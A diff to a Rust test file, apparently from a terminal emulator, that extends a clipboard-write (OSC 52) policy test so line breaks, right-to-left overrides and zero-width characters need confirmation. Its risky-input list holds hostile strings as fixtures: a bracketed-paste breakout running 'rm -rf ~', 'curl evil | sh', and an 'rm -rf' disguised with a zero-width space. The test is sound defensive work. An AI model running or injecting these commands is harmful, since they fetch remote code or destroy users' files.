@@ -199,14 +199,21 @@ fn osc52_write_setting_maps_to_verdicts() {
 }
 
 #[test]
-fn osc52_write_with_control_characters_needs_confirmation() {
+fn osc52_write_with_line_breaks_or_hidden_characters_needs_confirmation() {
     let allow = EscapePolicy::new(Osc52Policy::Allow);
-    for plain in [&b""[..], b"a\tb\r\nc", "\u{e9}t\u{e9}".as_bytes()] {
+    for plain in [&b""[..], b"a\tb c", "\u{e9}t\u{e9}".as_bytes()] {
         assert_eq!(allow.clipboard_write_verdict(&write(plain)), Verdict::Allow);
     }
-    // Bracketed-paste breakout, C1 CSI, DEL, and non-UTF-8 bytes.
+    // Bracketed-paste breakout, line breaks, a right-to-left override, a zero-width space,
+    // C1 CSI, DEL, and non-UTF-8 bytes.
     for risky in [
         &b"x\x1b[201~rm -rf ~\n"[..],
+        b"a\tb\r\nc",
+        b"harmless\ncurl evil | sh\n",
+        b"a\rb",
+        "a\u{2028}b".as_bytes(),
+        "abc\u{202e}fed".as_bytes(),
+        "rm\u{200b} -rf".as_bytes(),
         "\u{9b}201~".as_bytes(),
         b"\x7f",
         b"\xff\xfe",
